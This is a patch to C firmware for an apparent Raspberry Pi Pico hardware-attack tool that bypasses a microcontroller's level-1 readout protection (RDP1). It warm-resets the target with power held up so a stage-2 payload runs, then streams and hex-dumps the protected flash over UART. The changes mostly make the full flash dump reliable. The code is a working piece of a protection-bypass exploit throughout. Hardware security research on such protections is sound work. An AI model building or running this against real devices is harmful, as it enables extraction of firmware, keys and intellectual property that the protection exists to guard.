+        // are preserved, so the reset-vector fetch is remapped to the stage-2 pointer.
+        gpio_set_mask(POWER_MASK);          // rail stays up — warm reset only
+        gpio_init(reset_pin);
+        gpio_set_dir(reset_pin, GPIO_OUT);
+        gpio_put(reset_pin, 0);             // assert nRST (warm)
+        sleep_ms(20);
+        gpio_put(reset_pin, 1);             // drive high
+        sleep_ms(50);
+        gpio_set_dir(reset_pin, GPIO_IN);   // release to pull-up
+        gpio_pull_up(reset_pin);
+    }
+
+    uart_cli_send("[6] Receiving flash dump via UART...\r\n");
 
     // Helper: receive exactly n bytes with timeout, returns bytes received
     #define BYPASS_TIMEOUT_US 5000000  // 5 second total timeout
     #define BYPASS_BYTE_TIMEOUT_US 500000  // 500ms idle = give up
 
     // --- Wait for "RDP1" header (scan byte-by-byte) ---
+    // Use DIRECT PL011 FR/DR polling (bit4 = RXFE) instead of uart_is_readable:
+    // the scope confirms correct 115200 "RDP1" on GP5 but the SDK readable check
+    // was seen returning empty, so read the hardware FIFO directly.
+    uart_hw_t *tgt_hw = uart_get_hw(TARGET_UART_ID);
+    #define BYP_RX_READY()  (!(tgt_hw->fr & (1u << 4)))
+    #define BYP_RX_BYTE()   ((uint8_t)(tgt_hw->dr & 0xFF))
     uint8_t hdr_state = 0;  // matching "RDP1" character by character
     const char *hdr_str = "RDP1";
     uint64_t rx_start = time_us_64();
@@ -3099,8 +3363,8 @@ void target_power_bypass(uint32_t max_attempts, uint32_t dump_bytes, uint32_t gl
     bool hdr_found = false;
 
     while (!hdr_found) {
-        if (uart_is_readable(TARGET_UART_ID)) {
-            uint8_t c = uart_getc(TARGET_UART_ID);
+        if (BYP_RX_READY()) {
+            uint8_t c = BYP_RX_BYTE();
             last_byte_time = time_us_64();
             if (c == hdr_str[hdr_state]) {
                 hdr_state++;
@@ -3124,13 +3388,13 @@ void target_power_bypass(uint32_t max_attempts, uint32_t dump_bytes, uint32_t gl
     uint8_t cpuid_buf[4];
     for (int i = 0; i < 4; i++) {
         uint64_t t0 = time_us_64();
-        while (!uart_is_readable(TARGET_UART_ID)) {
+        while (!BYP_RX_READY()) {
             if (time_us_64() - t0 > BYPASS_BYTE_TIMEOUT_US) {
                 uart_cli_send("ERROR: Timeout reading CPUID\r\n");
                 goto bypass_cleanup;
             }
         }
-        cpuid_buf[i] = uart_getc(TARGET_UART_ID);
+        cpuid_buf[i] = BYP_RX_BYTE();
     }
     uint32_t cpuid = cpuid_buf[0] | (cpuid_buf[1] << 8) |
                     (cpuid_buf[2] << 16) | (cpuid_buf[3] << 24);
@@ -3144,65 +3408,63 @@ void target_power_bypass(uint32_t max_attempts, uint32_t dump_bytes, uint32_t gl
     else
         uart_cli_send("\r\n");
 
-    // --- Stream flash data, printing as we receive ---
+    // --- Stream flash, host-paced: each ACK (0x06) releases one 16-byte chunk
+    //     from the payload, which blocks on RX between chunks. The FIFO never
+    //     overruns, so we can hex+ASCII print each line at our leisure — this is
+    //     what makes the full 512 KB dump reliable (no flow-control race, no
+    //     dropped tail the free-running stream used to lose past ~256 B). ---
     uart_cli_send("\r\n=== RDP1 BYPASS — FLASH DUMP ===\r\n");
-    uart_cli_printf("Dumping %lu bytes from 0x08000000:\r\n", dump_bytes);
+    uart_cli_printf("Dumping %lu bytes from 0x08000000 (ACK-paced)...\r\n", dump_bytes);
 
     uint32_t rx_total = 0;
     uint8_t line_buf[16];
-    uint32_t line_pos = 0;
+    bool dump_ok = true;
 
     while (rx_total < dump_bytes) {
+        uint32_t want = dump_bytes - rx_total;
+        if (want > 16) want = 16;
+
+        uart_putc_raw(TARGET_UART_ID, 0x06);   // ACK -> release next 16-byte chunk
+
+        uint32_t got = 0;
         uint64_t t0 = time_us_64();
-        while (!uart_is_readable(TARGET_UART_ID)) {
-            if (time_us_64() - t0 > BYPASS_BYTE_TIMEOUT_US) {
-                // Flush partial line
-                if (line_pos > 0) {
-                    uint32_t line_addr = 0x08000000 + rx_total - line_pos;
-                    uart_cli_printf("0x%08lX:", line_addr);
-                    for (uint32_t j = 0; j < line_pos; j++)
-                        uart_cli_printf(" %02X", line_buf[j]);
-                    for (uint32_t j = line_pos; j < 16; j++)
-                        uart_cli_send("   ");
-                    uart_cli_send("  ");
-                    for (uint32_t j = 0; j < line_pos; j++) {
-                        char c = line_buf[j];
-                        uart_cli_printf("%c", (c >= 32 && c <= 126) ? c : '.');
-                    }
-                    uart_cli_send("\r\n");
-                }
-                uart_cli_printf("\r\nERROR: Timeout after %lu of %lu bytes\r\n", rx_total, dump_bytes);
-                goto bypass_reset;
+        while (got < want) {
+            if (BYP_RX_READY()) {
+                line_buf[got++] = BYP_RX_BYTE();
+                t0 = time_us_64();
+            } else if (time_us_64() - t0 > BYPASS_BYTE_TIMEOUT_US) {
+                dump_ok = false;
+                break;
             }
         }
-        line_buf[line_pos++] = uart_getc(TARGET_UART_ID);
-        rx_total++;
 
-        if (line_pos == 16 || rx_total == dump_bytes) {
-            uint32_t line_addr = 0x08000000 + rx_total - line_pos;
-            uart_cli_printf("0x%08lX:", line_addr);
-            for (uint32_t j = 0; j < line_pos; j++)
-                uart_cli_printf(" %02X", line_buf[j]);
-            for (uint32_t j = line_pos; j < 16; j++)
-                uart_cli_send("   ");
-            uart_cli_send("  ");
-            for (uint32_t j = 0; j < line_pos; j++) {
-                char c = line_buf[j];
-                uart_cli_printf("%c", (c >= 32 && c <= 126) ? c : '.');
-            }
-            uart_cli_send("\r\n");
-            line_pos = 0;
+        uint32_t line_addr = 0x08000000 + rx_total;
+        uart_cli_printf("0x%08lX:", (unsigned long)line_addr);
+        for (uint32_t j = 0; j < got; j++) uart_cli_printf(" %02X", line_buf[j]);
+        for (uint32_t j = got; j < 16; j++) uart_cli_send("   ");
+        uart_cli_send("  ");
+        for (uint32_t j = 0; j < got; j++) {
+            char c = line_buf[j];
+            uart_cli_printf("%c", (c >= 32 && c <= 126) ? c : '.');
+        }
+        uart_cli_send("\r\n");
+
+        rx_total += got;
+        if (!dump_ok) {
+            uart_cli_printf("\r\nERROR: timeout after %lu of %lu bytes\r\n",
+                            (unsigned long)rx_total, (unsigned long)dump_bytes);
+            break;
         }
     }
 
-    uart_cli_printf("\r\nDump complete: %lu bytes received\r\n", rx_total);
+    if (dump_ok)
+        uart_cli_printf("\r\nDump complete: %lu bytes received\r\n", (unsigned long)rx_total);
 
-bypass_reset:
-    // Reset the target to stop the payload streaming
-    uart_cli_send("[7] Power cycling target...\r\n");
+    // Power-cycle the target out of the (now blocked) dump loop to a clean boot.
     gpio_clr_mask(POWER_MASK);
     sleep_ms(100);
     gpio_set_mask(POWER_MASK);
+    target_uart_init(4, 5, 115200);
 
 bypass_cleanup:
     // Restore boot pins
